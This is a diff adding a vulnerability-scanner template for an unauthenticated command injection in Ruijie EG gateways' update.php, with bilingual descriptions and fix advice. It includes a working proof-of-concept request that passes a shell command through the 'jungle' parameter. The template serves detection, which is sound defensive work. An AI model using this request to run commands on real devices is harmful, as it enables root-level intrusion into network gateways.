@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-ruijieeg-update-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/update.php?jungle=id"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "jungle 参数直接作为命令执行"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: regex
+    Content: "uid=[0-9]+.*gid=[0-9]+"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [rce, firewall]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "锐捷 EG 易网关 update.php 远程命令执行"
+    Description: |
+      锐捷 EG 易网关 /update.php 的 jungle 参数未做任何过滤即作为系统命令执行，未授权获取设备 root 权限。
+      判定依据：传 jungle=id 后响应回显 uid=/gid= 的 id 命令输出；升级接口正常不返回命令输出，误报率低。
+    Solution: |
+      升级设备固件；删除或禁用 update.php 调试接口；限制管理面访问来源。
+  en:
+    Name: "Ruijie EG Gateway update.php RCE"
+    Description: |
+      The jungle parameter of /update.php on Ruijie EG gateways is executed directly as a system command without any filtering, yielding root-level control unauthenticated.
+      Detection: jungle=id echoes id output (uid=/gid=); the update endpoint never returns command output normally.
+    Solution: |
+      Upgrade firmware; remove or disable the update.php debug endpoint; restrict management access.
